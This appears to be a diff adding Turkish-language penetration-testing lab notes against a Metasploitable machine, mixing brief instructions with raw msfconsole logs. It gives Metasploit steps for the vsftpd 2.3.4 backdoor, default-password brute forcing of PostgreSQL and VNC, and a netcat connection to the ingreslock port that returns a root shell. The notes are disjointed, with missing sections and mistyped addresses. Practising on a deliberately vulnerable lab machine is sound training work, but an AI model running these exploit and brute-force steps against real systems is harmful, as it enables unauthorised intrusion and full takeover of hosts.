@@ -1,0 +1,165 @@
+1. vsftpd 2.3.4 (Port 21) - Arka Kapı (Backdoor)
+Bu sürümde, kullanıcı adının sonuna :) eklendiğinde 6200 portunda bir shell açan ünlü bir backdoor vardır.
+
+MSF Modülü: exploit/unix/ftp/vsftpd_234_backdoor
+
+Adımlar:
+
+msfconsole
+
+use exploit/unix/ftp/vsftpd_234_backdoor
+
+set RHOSTS [Hedef_IP]
+
+exploit
+
+
+
+sızma denemeleri yapılır.
+
+Tarama Modülü: auxiliary/scanner/postgres/postgres_login
+
+Adımlar:
+
+use auxiliary/scanner/postgres/postgres_login
+
+set RHOSTS [Hedef_IP]
+
+run (Varsayılan kullanıcı "postgres" ise ve şifre boşsa giriş yapar.)
+msf > └─$ psql -h [Hedef_IP] -U postgres -d template1~  
+[-] Unknown command: └─$. Run the help command for more details.
+msf > └─$ psql -h [Hedef_IP] -U postgres -d template1~  
+[-] Unknown command: └─$. Run the help command for more details.
+msf > psql -h 129.168.111.10 -U postgres -d template1
+[*] exec: psql -h 129.168.111.10 -U postgres -d template1
+
+psql: error: connection to server at "129.168.111.10", port 5432 failed: Connection refused
+        Is the server running on that host and accepting TCP/IP connections?
+msf > use auxiliary/scanner/postgres/postgres_login
+[*] New in Metasploit 6.4 - The CreateSession option within this module can open an interactive session
+msf auxiliary(scanner/postgres/postgres_login) > set RHOSTS 129.168.111.10
+RHOSTS => 129.168.111.10
+msf auxiliary(scanner/postgres/postgres_login) > run
+[!] 129.168.111.10:5432   - No active DB -- Credential data will not be saved!
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: :@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: :tiger@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: :postgres@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: :password@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: :admin@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: postgres:@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: postgres:tiger@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: postgres:postgres@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: postgres:password@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: postgres:admin@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: scott:@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: scott:tiger@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: scott:postgres@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: scott:password@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: scott:admin@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: admin:@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: admin:tiger@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: admin:postgres@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: admin:password@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: admin:admin@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: postgres:postgres@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: postgres:password@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: postgres:admin@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: admin:admin@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[-] 129.168.111.10:5432   - 129.168.111.10:5432 - LOGIN FAILED: admin:password@template1 (Incorrect: The connection with (129.168.111.10:5432) timed out.)
+[*] 129.168.111.10:5432   - Scanned 1 of 1 hosts (100% complete)
+[*] 129.168.111.10:5432   - Bruteforce completed, 0 credentials were successful.
+[*] 129.168.111.10:5432   - You can open a Postgres session with these credentials and CreateSession set to true
+[*] Auxiliary module execution completed
+msf auxiliary(scanner/postgres/postgres_login) > 
+
+
+
+
+
+
+
+
+
+4. VNC (Port 5900) - Uzak Masaüstü
+VNC genellikle zayıf bir şifreyle (örneğin: password) korunur.
+
+Kaba Kuvvet (Brute Force): 1. use auxiliary/scanner/vnc/vnc_login
+2. set RHOSTS [Hedef_IP]
+3. run
+┌──(kali㉿kali)-[~]
+└─$ msfconsole
+Metasploit tip: Bind your reverse shell to a tunnel with set 
+ReverseListenerBindAddress <tunnel_address> and set 
+ReverseListenerBindPort <tunnel_port> (e.g., ngrok)
+                                                  
+                          ########                  #
+                      #################            #
+                   ######################         #
+                  #########################      #
+                ############################
+               ##############################
+               ###############################
+              ###############################
+              ##############################
+                              #    ########   #
+                 ##        ###        ####   ##
+                                      ###   ###
+                                    ####   ###
+               ####          ##########   ####
+               #######################   ####
+                 ####################   ####
+                  ##################  ####
+                    ############      ##
+                       ########        ###
+                      #########        #####
+                    ############      ######
+                   ########      #########
+                     #####       ########
+                       ###       #########
+                      ######    ############
+                     #######################
+                     #   #   ###  #   #   ##
+                     ########################
+                      ##     ##   ##     ##
+                            https://metasploit.com
+
+
+       =[ metasploit v6.4.99-dev                                ]
++ -- --=[ 2,572 exploits - 1,317 auxiliary - 1,683 payloads     ]
++ -- --=[ 433 post - 49 encoders - 13 nops - 9 evasion          ]
+
+Metasploit Documentation: https://docs.metasploit.com/
+The Metasploit Framework is a Rapid7 Open Source Project
+
+[*] Starting persistent handler(s)...
+msf > use auxiliary/scanner/vnc/vnc_login
+msf auxiliary(scanner/vnc/vnc_login) > set RHOSTS 129.168.111.10
+RHOSTS => 129.168.111.10
+msf auxiliary(scanner/vnc/vnc_login) > set LHOST 129.168.111.128
+[!] Unknown datastore option: LHOST. Did you mean RHOST?
+LHOST => 129.168.111.128
+msf auxiliary(scanner/vnc/vnc_login) > run
+[*] 129.168.111.10:5900   - 129.168.111.10:5900 - Starting VNC login sweep
+[!] 129.168.111.10:5900   - No active DB -- Credential data will not be saved!
+[-] 129.168.111.10:5900   - 129.168.111.10:5900 - LOGIN FAILED: <BLANK>:password (Unable to Connect: The connection with (129.168.111.10:5900) timed out.)
+[*] 129.168.111.10:5900   - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+msf auxiliary(scanner/vnc/vnc_login) > nc -v 129.168.111.10 1524
+[*] exec: nc -v 129.168.111.10 1524
+
+129.168.111.10: inverse host lookup failed: Unknown host
+(UNKNOWN) [129.168.111.10] 1524 (ingreslock) : Connection refused
+msf auxiliary(scanner/vnc/vnc_login) > nc -v 129.168.111.10 1524
+[*] exec: nc -v 129.168.111.10 1524
+
+129.168.111.10: inverse host lookup failed: Unknown host
+(UNKNOWN) [129.168.111.10] 1524 (ingreslock) : Connection refused
+msf auxiliary(scanner/vnc/vnc_login) > nc -v 192.168.111.10 1524
+[*] exec: nc -v 192.168.111.10 1524
+
+192.168.111.10: inverse host lookup failed: Unknown host
+(UNKNOWN) [192.168.111.10] 1524 (ingreslock) open
+root@metasploitable:/# whoami
+root
+root@metasploitable:/# 
+
